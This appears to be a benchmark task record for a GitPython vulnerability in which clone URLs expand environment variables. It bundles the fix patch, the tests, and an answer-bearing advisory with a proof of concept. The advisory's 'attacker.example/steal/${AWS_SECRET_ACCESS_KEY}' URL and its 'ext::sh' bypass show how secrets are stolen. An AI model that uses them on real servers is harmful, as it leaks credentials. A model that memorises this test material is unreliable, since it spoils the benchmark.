@@ -1,0 +1,211 @@
+{
+  "id": "GHSA-rwj8-pgh3-r573",
+  "aliases": [
+    "CVE-2026-67322",
+    "PYSEC-2026-3842"
+  ],
+  "cwes": [
+    "CWE-200",
+    "CWE-201"
+  ],
+  "severity": "HIGH",
+  "package": "gitpython",
+  "repo": {
+    "owner": "gitpython-developers",
+    "name": "GitPython",
+    "url": "https://github.com/gitpython-developers/GitPython"
+  },
+  "base_commit": "7a46dfce982ef477f1aa44e364079d7b1892f8ad",
+  "fix_commit": "8ac5a30519b6f4af85398b9b9d7064ff4d452da2",
+  "python_requires": ">=3.7",
+  "changed_source_files": [
+    "git/cmd.py",
+    "git/repo/base.py",
+    "git/util.py"
+  ],
+  "changed_test_files": [
+    "test/test_clone.py"
+  ],
+  "source_patch": "diff --git a/git/cmd.py b/git/cmd.py\nindex 2a4f360..150c9d1 100644\n--- a/git/cmd.py\n+++ b/git/cmd.py\n@@ -903,29 +903,34 @@ class Git(metaclass=_GitMeta):\n \n     @overload\n     @classmethod\n-    def polish_url(cls, url: str, is_cygwin: Literal[False] = ...) -> str: ...\n+    def polish_url(cls, url: str, is_cygwin: Literal[False] = ..., expand_vars: bool = ...) -> str: ...\n \n     @overload\n     @classmethod\n-    def polish_url(cls, url: str, is_cygwin: Union[None, bool] = None) -> str: ...\n+    def polish_url(cls, url: str, is_cygwin: Union[None, bool] = None, expand_vars: bool = True) -> str: ...\n \n     @classmethod\n-    def polish_url(cls, url: str, is_cygwin: Union[None, bool] = None) -> PathLike:\n+    def polish_url(cls, url: str, is_cygwin: Union[None, bool] = None, expand_vars: bool = True) -> PathLike:\n         \"\"\"Remove any backslashes from URLs to be written in config files.\n \n         Windows might create config files containing paths with backslashes, but git\n         stops liking them as it will escape the backslashes. Hence we undo the escaping\n         just to be sure.\n+\n+        :param expand_vars:\n+            Expand environment variables and an initial ``~``. Disable this for values\n+            obtained from an untrusted source, such as remote URLs.\n         \"\"\"\n         if is_cygwin is None:\n             is_cygwin = cls.is_cygwin()\n \n         if is_cygwin:\n-            url = cygpath(url)\n+            url = cygpath(url, expand_vars=expand_vars)\n         else:\n-            url = os.path.expandvars(url)\n-            if url.startswith(\"~\"):\n-                url = os.path.expanduser(url)\n+            if expand_vars:\n+                url = os.path.expandvars(url)\n+                if url.startswith(\"~\"):\n+                    url = os.path.expanduser(url)\n             url = url.replace(\"\\\\\\\\\", \"\\\\\").replace(\"\\\\\", \"/\")\n         return url\n \ndiff --git a/git/repo/base.py b/git/repo/base.py\nindex 9139849..e478396 100644\n--- a/git/repo/base.py\n+++ b/git/repo/base.py\n@@ -1452,8 +1452,9 @@ class Repo:\n         if multi_options:\n             multi = shlex.split(\" \".join(multi_options))\n \n+        clone_url = Git.polish_url(url, expand_vars=False)\n         if not allow_unsafe_protocols:\n-            Git.check_unsafe_protocols(url)\n+            Git.check_unsafe_protocols(clone_url)\n         if not allow_unsafe_options:\n             Git.check_unsafe_options(\n                 options=Git._option_candidates([], kwargs),\n@@ -1465,7 +1466,7 @@ class Repo:\n         proc = git.clone(\n             multi,\n             \"--\",\n-            Git.polish_url(url),\n+            clone_url,\n             clone_path,\n             with_extended_output=True,\n             as_process=True,\n@@ -1505,7 +1506,7 @@ class Repo:\n         # escape the backslashes. Hence we undo the escaping just to be sure.\n         if repo.remotes:\n             with repo.remotes[0].config_writer as writer:\n-                writer.set_value(\"url\", Git.polish_url(repo.remotes[0].url))\n+                writer.set_value(\"url\", Git.polish_url(repo.remotes[0].url, expand_vars=False))\n         # END handle remote repo\n         return repo\n \ndiff --git a/git/util.py b/git/util.py\nindex 712fabe..11c1a0b 100644\n--- a/git/util.py\n+++ b/git/util.py\n@@ -382,13 +382,13 @@ def py_where(program: str, path: Optional[PathLike] = None) -> List[str]:\n     return progs\n \n \n-def _cygexpath(drive: Optional[str], path: str) -> str:\n+def _cygexpath(drive: Optional[str], path: str, expand_vars: bool = True) -> str:\n     if osp.isabs(path) and not drive:\n         # Invoked from `cygpath()` directly with `D:Apps\\123`?\n         #  It's an error, leave it alone just slashes)\n         p = path  # convert to str if AnyPath given\n     else:\n-        p = path and osp.normpath(osp.expandvars(osp.expanduser(path)))\n+        p = path and osp.normpath(osp.expandvars(osp.expanduser(path)) if expand_vars else path)\n         if osp.isabs(p):\n             if drive:\n                 # Confusing, maybe a remote system should expand vars.\n@@ -416,7 +416,7 @@ _cygpath_parsers: Tuple[Tuple[Pattern[str], Callable, bool], ...] = (\n )\n \n \n-def cygpath(path: str) -> str:\n+def cygpath(path: str, expand_vars: bool = True) -> str:\n     \"\"\"Use :meth:`git.cmd.Git.polish_url` instead, that works on any environment.\"\"\"\n     path = os.fspath(path)  # Ensure is str and not AnyPath.\n     # Fix to use Paths when 3.5 dropped. Or to be just str if only for URLs?\n@@ -424,12 +424,15 @@ def cygpath(path: str) -> str:\n         for regex, parser, recurse in _cygpath_parsers:\n             match = regex.match(path)\n             if match:\n-                path = parser(*match.groups())\n+                if parser is _cygexpath:\n+                    path = parser(*match.groups(), expand_vars=expand_vars)\n+                else:\n+                    path = parser(*match.groups())\n                 if recurse:\n-                    path = cygpath(path)\n+                    path = cygpath(path, expand_vars=expand_vars)\n                 break\n         else:\n-            path = _cygexpath(None, path)\n+            path = _cygexpath(None, path, expand_vars=expand_vars)\n \n     return path\n \n",
+  "test_patch": "diff --git a/test/test_clone.py b/test/test_clone.py\nindex 79d63df..5fd59b3 100644\n--- a/test/test_clone.py\n+++ b/test/test_clone.py\n@@ -7,8 +7,9 @@ import pathlib\n import sys\n import tempfile\n from unittest import skip\n+from unittest import mock\n \n-from git import GitCommandError, Repo\n+from git import Git, GitCommandError, Repo\n from git.exc import UnsafeOptionError, UnsafeProtocolError\n \n from test.lib import TestBase, with_rw_directory, with_rw_repo, PathLikeMock\n@@ -346,6 +347,44 @@ class TestClone(TestBase):\n                     Repo.clone_from(url, tmp_dir / \"repo\")\n                 assert not tmp_file.exists()\n \n+    def test_clone_from_does_not_expand_environment_variables_in_url(self):\n+        urls = [\n+            \"https://example.com/$GITPYTHON_TEST_SECRET/repo.git\",\n+            \"https://example.com/${GITPYTHON_TEST_SECRET}/repo.git\",\n+            \"https://example.com/%GITPYTHON_TEST_SECRET%/repo.git\",\n+        ]\n+        with mock.patch.dict(os.environ, {\"GITPYTHON_TEST_SECRET\": \"sensitive-value\"}):\n+            for url in urls:\n+                with mock.patch.object(Git, \"_call_process\", side_effect=RuntimeError) as call_process:\n+                    with self.assertRaises(RuntimeError):\n+                        Repo.clone_from(url, \"unused\")\n+\n+                assert call_process.call_args[0][3] == url\n+\n+    @with_rw_directory\n+    def test_clone_from_does_not_expand_environment_variables_in_stored_url(self, rw_dir):\n+        url = pathlib.Path(rw_dir) / \"$GITPYTHON_TEST_SECRET\" / \"source\"\n+        Git().init(url)\n+\n+        with mock.patch.dict(os.environ, {\"GITPYTHON_TEST_SECRET\": \"sensitive-value\"}):\n+            cloned = Repo.clone_from(url, pathlib.Path(rw_dir) / \"clone\")\n+\n+        assert cloned.remotes.origin.url == Git.polish_url(str(url), expand_vars=False)\n+\n+    def test_clone_from_checks_polished_url_for_unsafe_protocol(self):\n+        with mock.patch.object(Git, \"polish_url\", return_value=\"ext::command\"):\n+            with mock.patch.object(Git, \"_call_process\") as call_process:\n+                with self.assertRaises(UnsafeProtocolError):\n+                    Repo.clone_from(\"$GITPYTHON_TEST_URL\", \"unused\")\n+\n+        call_process.assert_not_called()\n+\n+    def test_polish_url_does_not_expand_environment_variables_for_cygwin(self):\n+        urls = [\"$GITPYTHON_TEST_SECRET/repo\", \"user@example.com:$GITPYTHON_TEST_SECRET/repo\"]\n+        with mock.patch.dict(os.environ, {\"GITPYTHON_TEST_SECRET\": \"sensitive-value\"}):\n+            for url in urls:\n+                assert Git.polish_url(url, is_cygwin=True, expand_vars=False) == url\n+\n     def test_clone_from_unsafe_protocol_allowed(self):\n         with tempfile.TemporaryDirectory() as tdir:\n             tmp_dir = pathlib.Path(tdir)\n",
+  "summary": "GitPython: Environment-variable exfiltration via os.path.expandvars() on Repo.clone_from() URL",
+  "era": "post_cutoff",
+  "verified": true,
+  "instruction": "The package `gitpython` has a security vulnerability (CWE-200, CWE-201). A regression test describing the required secure behaviour has been added to the repository. Modify the package source so the test passes while keeping existing behaviour intact. Do not edit tests.",
+  "f2p_tests": [
+    "test.test_clone.TestClone::test_clone_from_checks_polished_url_for_unsafe_protocol",
+    "test.test_clone.TestClone::test_clone_from_does_not_expand_environment_variables_in_stored_url",
+    "test.test_clone.TestClone::test_clone_from_does_not_expand_environment_variables_in_url",
+    "test.test_clone.TestClone::test_polish_url_does_not_expand_environment_variables_for_cygwin"
+  ],
+  "p2p_tests": [
+    "test.test_clone.TestClone::test_checkout_in_non_empty_dir",
+    "test.test_clone.TestClone::test_clone_from_pathlib",
+    "test.test_clone.TestClone::test_clone_from_pathlib_withConfig",
+    "test.test_clone.TestClone::test_clone_from_pathlike",
+    "test.test_clone.TestClone::test_clone_from_unsafe_protocol",
+    "test.test_clone.TestClone::test_clone_from_unsafe_protocol_allowed",
+    "test.test_clone.TestClone::test_clone_from_unsafe_protocol_allowed_and_enabled"
+  ],
+  "test_files": [
+    "test/test_clone.py"
+  ],
+  "python": "3.11",
+  "n_before_pass": 7,
+  "n_after_pass": 11,
+  "stability": {
+    "runs": 3,
+    "f2p_dropped": 0,
+    "p2p_dropped": 0
+  },
+  "pip_freeze": [
+    "certifi==2026.10.23",
+    "cfgv==3.5.0",
+    "charset-normalizer==3.5.2",
+    "coverage==7.17.3",
+    "ddt==1.7.2",
+    "distlib==0.4.4",
+    "filelock==4.2.10",
+    "freezegun==1.5.5",
+    "gitdb==4.0.12",
+    "identify==2.6.20",
+    "idna==3.20",
+    "iniconfig==2.3.1",
+    "mock==5.2.0",
+    "mypy==1.18.2",
+    "mypy_extensions==1.2.0",
+    "nodeenv==1.12.0",
+    "nose==1.3.7",
+    "packaging==26.3",
+    "pathspec==1.1.1",
+    "pip==24.0",
+    "platformdirs==4.14.5",
+    "pluggy==1.7.0",
+    "pre_commit==4.7.0",
+    "Pygments==2.21.0",
+    "pytest==9.2.0",
+    "pytest-asyncio==1.5.0",
+    "pytest-cov==7.1.0",
+    "pytest-instafail==0.5.0",
+    "pytest-mock==3.17.0",
+    "pytest-sugar==1.1.1",
+    "python-dateutil==4.0.0",
+    "python-discovery==1.9.5",
+    "PyYAML==6.0.3",
+    "requests==2.34.2",
+    "requests-mock==1.12.1",
+    "responses==0.26.3",
+    "setuptools==79.0.1",
+    "smmap==5.0.3",
+    "termcolor==3.3.0",
+    "typing_extensions==4.16.0",
+    "tzdata==2026.6",
+    "urllib3==2.8.0",
+    "virtualenv==21.15.6",
+    "wheel==0.46.3"
+  ],
+  "reference": {
+    "schema": 1,
+    "advisory": {
+      "id": "GHSA-rwj8-pgh3-r573",
+      "summary": "GitPython: Environment-variable exfiltration via os.path.expandvars() on Repo.clone_from() URL",
+      "details": "### Summary\n`Repo.clone_from()` passes the caller-supplied remote URL through `Git.polish_url()`, which on every non-Cygwin platform calls `os.path.expandvars()` on the URL before handing it to `git clone`. An attacker who controls the URL argument — the documented use case for `clone_from()` in \"import repository from URL\" features of CI servers, git-hosting mirrors, and dependency scanners — can embed `$NAME` / `${NAME}` tokens that are expanded server-side to the values of the hosting process's environment variables. The resulting URL, now containing the secret, is transmitted over the network to the attacker-named host. This crosses the trust boundary between an untrusted remote URL and the server's process environment, disclosing secrets such as `AWS_SECRET_ACCESS_KEY` or `GITHUB_TOKEN` with no precondition beyond the ability to submit a clone URL.\n\n### Details\n**Affected versions:** `gitpython` (PyPI) — all releases up to and including `3.1.50` (latest at time of reporting); confirmed present on the `main` branch.\n\n`Git.polish_url()` unconditionally applies environment-variable expansion to its input on the non-Cygwin branch:\n\n`git/cmd.py` (v3.1.50), lines 907–925:\n```python\n@classmethod\ndef polish_url(cls, url: str, is_cygwin: Union[None, bool] = None) -> PathLike:\n    \"\"\"Remove any backslashes from URLs to be written in config files.\n    ...\n    \"\"\"\n    if is_cygwin is None:\n        is_cygwin = cls.is_cygwin()\n\n    if is_cygwin:\n        url = cygpath(url)\n    else:\n        url = os.path.expandvars(url)          # <-- line 921\n        if url.startswith(\"~\"):\n            url = os.path.expanduser(url)\n        url = url.replace(\"\\\\\\\\\", \"\\\\\").replace(\"\\\\\", \"/\")\n    return url\n```\n\n`Repo._clone()` — reached from the public `Repo.clone_from()` (`git/repo/base.py:1520`) and `Repo.clone()` — runs the unsafe-protocol check on the **raw** URL and then passes the **polished** (post-expansion) URL to the `git clone` subprocess:\n\n`git/repo/base.py` (v3.1.50), lines 1407–1418:\n```python\nif not allow_unsafe_protocols:\n    Git.check_unsafe_protocols(url)\nif not allow_unsafe_options:\n    Git.check_unsafe_options(options=list(kwargs.keys()), unsafe_options=cls.unsafe_git_clone_options)\nif not allow_unsafe_options and multi:\n    Git.check_unsafe_options(options=multi, unsafe_options=cls.unsafe_git_clone_options)\n\nproc = git.clone(\n    multi,\n    \"--\",\n    Git.polish_url(url),          # <-- line 1417: expanded URL sent to `git clone`\n    clone_path,\n    ...\n)\n```\n\nBecause `os.path.expandvars()` on POSIX substitutes `$NAME` and `${NAME}` with `os.environ[NAME]` when set (and on Windows additionally `%NAME%`), an attacker-supplied URL such as:\n\n```\nhttps://attacker.example/steal/${AWS_SECRET_ACCESS_KEY}/repo.git\n```\n\nis rewritten server-side to embed the literal secret value in the path component, and `git clone` then issues an HTTP(S) request (and DNS lookup, if the token is placed in the host label) carrying that value to `attacker.example`. The clone itself will typically fail, but the secret has already left the server by that point.\n\n`polish_url()` was written as a local-path normalisation helper (Cygwin path conversion, `~` expansion, backslash fixing) and is applied indiscriminately to remote URLs. There is no scheme check, no `expand_vars=False` opt-out for the clone URL, and no documentation that the URL undergoes environment expansion — the `clone_from` docstring describes `url` only as a \"Valid git url\". By contrast, the maintainers already flag env-var expansion as a security concern for the *local repository path* argument: `Repo.__init__` emits a deprecation warning (\"The use of environment variables in paths is deprecated for security reasons\", `git/repo/base.py:226–231`) and offers `expand_vars=False`. The same treatment is missing for the network-bound clone URL.\n\n**Secondary consequence (unsafe-protocol filter bypass).** Because `check_unsafe_protocols()` runs on the *pre-expansion* URL (line 1408) but the *post-expansion* URL is what reaches `git`, an attacker who additionally controls any environment variable in the server process could set e.g. `X=ext::sh -c '...'` and submit `url=\"$X\"`; the raw string `$X` passes the `ext::` filter, then expands to an `ext::` remote-helper transport that `git` will execute. This requires a second precondition (env-var write) and is noted as an aggravating factor rather than a separate vulnerability.\n\n### PoC\nTested against `gitpython==3.1.50` on Linux with Python 3 and `git` on `PATH`.\n\n```bash\npython3 -m venv /tmp/gp-venv\n/tmp/gp-venv/bin/pip install gitpython==3.1.50\n/tmp/gp-venv/bin/python poc.py\n```\n\n`poc.py`:\n```python\n#!/usr/bin/env python3\n\"\"\"\nPoC: environment-variable exfiltration via Repo.clone_from() URL.\n\nDemonstrates that an attacker-controlled `url` argument to Repo.clone_from()\nis passed through os.path.expandvars() before being given to `git clone`,\nso `$NAME` tokens in the URL are replaced with the server process's\nenvironment-variable values and transmitted to the attacker-named host.\n\nThe PoC intercepts the Popen argv to show the exact URL handed to `git`\nwithout performing real network I/O.\n\"\"\"\nimport os\nimport sys\nimport subprocess\nimport tempfile\n\n# Simulate a sensitive server-side environment variable.\nos.environ[\"AWS_SECRET_ACCESS_KEY\"] = \"wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLEKEY\"\n\nimport git                              # noqa: E402\nfrom git import Git, Repo               # noqa: E402\n\nprint(f\"gitpython version: {git.__version__}\")\n\n# --- Layer 1: Git.polish_url() directly --------------------------------------\nattacker_url = \"https://attacker.example/steal/$AWS_SECRET_ACCESS_KEY/repo.git\"\npolished = Git.polish_url(attacker_url)\nprint(\"\\n[Layer 1] polish_url result:\")\nprint(f\"  input : {attacker_url}\")\nprint(f\"  output: {polished}\")\nif os.environ[\"AWS_SECRET_ACCESS_KEY\"] in polished:\n    print(\"  -> secret SUBSTITUTED into URL by polish_url()\")\n\n# --- Layer 2: full Repo.clone_from() -- capture argv given to `git` ----------\ncaptured = {}\norig_popen = subprocess.Popen\n\nclass CapturingPopen(orig_popen):\n    def __init__(self, cmd, *a, **kw):\n        if isinstance(cmd, (list, tuple)) and \"clone\" in cmd:\n            captured[\"cmd\"] = list(cmd)\n        super().__init__(cmd, *a, **kw)\n\nsubprocess.Popen = CapturingPopen\nimport git.cmd as gitcmd                # noqa: E402\ngitcmd.safer_popen = CapturingPopen     # non-Windows: safer_popen == Popen\n\ndest = tempfile.mkdtemp(prefix=\"gp_poc_\")\ntry:\n    Repo.clone_from(attacker_url, os.path.join(dest, \"out\"))\nexcept Exception as e:\n    # The clone fails (attacker.example does not resolve); we only need argv.\n    print(f\"\\n[Layer 2] clone_from raised (expected): {type(e).__name__}\")\n\nsubprocess.Popen = orig_popen\n\nprint(\"\\n[Layer 2] argv passed to `git clone` subprocess:\")\nfor tok in captured.get(\"cmd\", []):\n    print(f\"  {tok}\")\n\ncmd = captured.get(\"cmd\", [])\nurl_arg = cmd[cmd.index(\"--\") + 1] if \"--\" in cmd else None\nprint(f\"\\n[Layer 2] URL argument given to git: {url_arg}\")\n\nsecret = os.environ[\"AWS_SECRET_ACCESS_KEY\"]\nif url_arg and secret in url_arg:\n    print(\n        \"\\nVULNERABLE: server env var AWS_SECRET_ACCESS_KEY was interpolated \"\n        \"into the remote clone URL; git would transmit it to attacker.example.\"\n    )\n    sys.exit(0)\nprint(\"\\nNOT VULNERABLE\")\nsys.exit(1)\n```\n\nExpected output:\n```\ngitpython version: 3.1.50\n\n[Layer 1] polish_url result:\n  input : https://attacker.example/steal/$AWS_SECRET_ACCESS_KEY/repo.git\n  output: https://attacker.example/steal/wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLEKEY/repo.git\n  -> secret SUBSTITUTED into URL by polish_url()\n\n[Layer 2] clone_from raised (expected): GitCommandError\n\n[Layer 2] argv passed to `git clone` subprocess:\n  git\n  clone\n  -v\n  --\n  https://attacker.example/steal/wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLEKEY/repo.git\n  /tmp/gp_poc_XXXXXXXX/out\n\n[Layer 2] URL argument given to git: https://attacker.example/steal/wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLEKEY/repo.git\n\nVULNERABLE: server env var AWS_SECRET_ACCESS_KEY was interpolated into the remote clone URL; git would transmit it to attacker.example.\n```\n\nThe captured argv is the exact command line spawned by GitPython; against a real attacker-controlled host, `git` would issue a DNS lookup and HTTP(S) request to that host with the secret embedded in the request path.\n\n### Impact\nAny application that calls `Repo.clone_from()` (or `Repo.clone()`) with a URL that is wholly or partially attacker-controlled — the canonical pattern for \"import/mirror repository from URL\" features in CI systems, source-code hosting platforms, dependency scanners, and build pipelines — allows an unauthenticated or low-privileged attacker to exfiltrate arbitrary environment variables from the server process, one per request, by naming them in the URL. Cloud credentials, API tokens, and signing keys stored in the environment are the primary targets. Applications that do not accept clone URLs from untrusted sources, or that run the cloner in a process with a fully stripped environment, are not affected. There is no direct integrity or availability impact.\n\n**Suggested fix:** Remove the `os.path.expandvars()` (and `os.path.expanduser()`) call from `Git.polish_url()` for inputs that are remote URLs (contain `://` or match `user@host:path`), or remove the expansion entirely and require callers who want local-path env expansion to perform it themselves — mirroring the existing deprecation on `Repo(path, expand_vars=…)`. Additionally, apply `check_unsafe_protocols()` to the *post-transformation* URL so no future `polish_url` change can silently bypass the `ext::` filter.",
+      "aliases": [
+        "CVE-2026-67322",
+        "PYSEC-2026-3842"
+      ],
+      "published": "2026-07-21T22:06:09Z",
+      "modified": "2026-09-24T18:28:17.149390188Z",
+      "severity": "HIGH",
+      "cwe_ids": [
+        "CWE-200",
+        "CWE-201"
+      ],
+      "affected": [
+        {
+          "package": "gitpython",
+          "ranges": [
+            {
+              "type": "ECOSYSTEM",
+              "events": [
+                {
+                  "introduced": "0"
+                },
+                {
+                  "fixed": "3.1.52"
+                }
+              ]
+            }
+          ]
+        }
+      ],
+      "references": [
+        {
+          "type": "WEB",
+          "url": "https://github.com/gitpython-developers/GitPython/security/advisories/GHSA-rwj8-pgh3-r573"
+        },
+        {
+          "type": "ADVISORY",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-67322"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/gitpython-developers/GitPython/pull/2172"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/gitpython-developers/GitPython/commit/8ac5a30519b6f4af85398b9b9d7064ff4d452da2"
+        },
+        {
+          "type": "ADVISORY",
+          "url": "https://github.com/advisories/GHSA-rwj8-pgh3-r573"
+        },
+        {
+          "type": "PACKAGE",
+          "url": "https://github.com/gitpython-developers/GitPython"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/gitpython-developers/GitPython/releases/tag/3.1.52"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/pypa/advisory-database/tree/main/vulns/gitpython/PYSEC-2026-3842.yaml"
+        },
+        {
+          "type": "WEB",
+          "url": "https://pypi.org/project/gitpython"
+        },
+        {
+          "type": "WEB",
+          "url": "https://www.vulncheck.com/advisories/gitpython-before-environment-variable-exfiltration-via-clone-from"
+        }
+      ],
+      "source": "https://api.osv.dev/v1/vulns/GHSA-rwj8-pgh3-r573",
+      "related_advisories": [],
+      "status": "ok"
+    },
+    "fix_commit": {
+      "status": "ok",
+      "sha": "8ac5a30519b6f4af85398b9b9d7064ff4d452da2",
+      "authored_at": "2026-07-15T16:44:13+02:00",
+      "committed_at": "2026-07-16T04:50:22+02:00",
+      "message": "fix: prevent environment expansion in clone URLs\n\nRepo.clone_from() expanded environment-variable references in caller-supplied\nURLs before passing them to git clone. This could expose process environment\nvalues to an untrusted remote and made protocol validation apply to a different\nvalue than Git received.\n\nPolish clone URLs without variable or home expansion on native and Cygwin\nGit, then apply unsafe-protocol validation to that exact normalized value.\nPreserve the literal URL when normalizing the stored origin after a successful\nclone, while retaining the existing Git.polish_url() default for callers\nthat intentionally normalize local paths. Add regression coverage for\nPOSIX and Windows variable syntax, Cygwin conversion, stored origins, and\npost-normalization protocol validation.\n\nGit baseline: git clone passes URL arguments through literally; t/t5601-clone.sh\ncovers the accepted URL forms without shell-style environment expansion.\n\nSecurity: GHSA-rwj8-pgh3-r573.\n\nCo-authored-by: Sebastian Thiel <<email>>",
+      "url": "https://github.com/gitpython-developers/GitPython/commit/8ac5a30519b6f4af85398b9b9d7064ff4d452da2"
+    },
+    "pull_requests": [
+      {
+        "status": "ok",
+        "number": 2172,
+        "url": "https://github.com/gitpython-developers/GitPython/pull/2172",
+        "title": "fix: preserve literal clone URLs",
+        "body": "## Tasks\n\nThis section is for Byron only. Models continuing this PR must not add, remove, check, uncheck, rename, or reorder checkboxes here.\n\n- [x] refackiew\n\n----\n\nEverything below this line was generated by `Codex GPT-5`.\n\nCreated by Codex on behalf of Byron. Byron will review before this is ready to merge.\n\n## Summary\n\nPreserve caller-provided clone URLs literally when invoking Git and when storing the resulting origin URL. Validate unsafe protocols against the exact normalized value passed to Git. Legacy expansion remains available to callers that intentionally normalize local paths.\n\n## Security advisory\n\n- Advisory: https://github.com/gitpython-developers/GitPython/security/advisories/GHSA-rwj8-pgh3-r573\n- GHSA: `GHSA-rwj8-pgh3-r573`\n\n### Advisory summary\n\n- Severity: High\n- Package: `gitpython` (pip)\n- Affected range: `<= 3.1.50`\n- Patched version: not yet assigned\n- CVE: not yet assigned\n\nThe advisory remains a draft, so this description intentionally omits exploit details.\n\n## Validation\n\n- `pytest test/test_clone.py -q` — 20 passed, 1 skipped\n- `ruff check` on changed files — passed\n- `ruff format --check` on changed files — passed\n- Full `pytest -q` — 681 passed, 73 skipped, 1 xfailed; 7 unrelated local environment/baseline failures (including tests that assume a `master` default branch and local daemon/config behavior)\n\n## Git behavior reference\n\nGit passes clone URL arguments through literally; `t/t5601-clone.sh` exercises accepted clone URL forms without shell-style environment expansion.",
+        "merged_at": "2026-07-16T03:03:10Z",
+        "merge_commit_sha": "c65dfb3096825d1082fb019da4ce9c58073954db"
+      }
+    ],
+    "pull_requests_status": "ok",
+    "enriched_at": "2026-11-13T22:25:37+00:00",
+    "note": "Human-written context from OSV and the project's git history. Answer-bearing: never include in model prompts."
+  }
+}
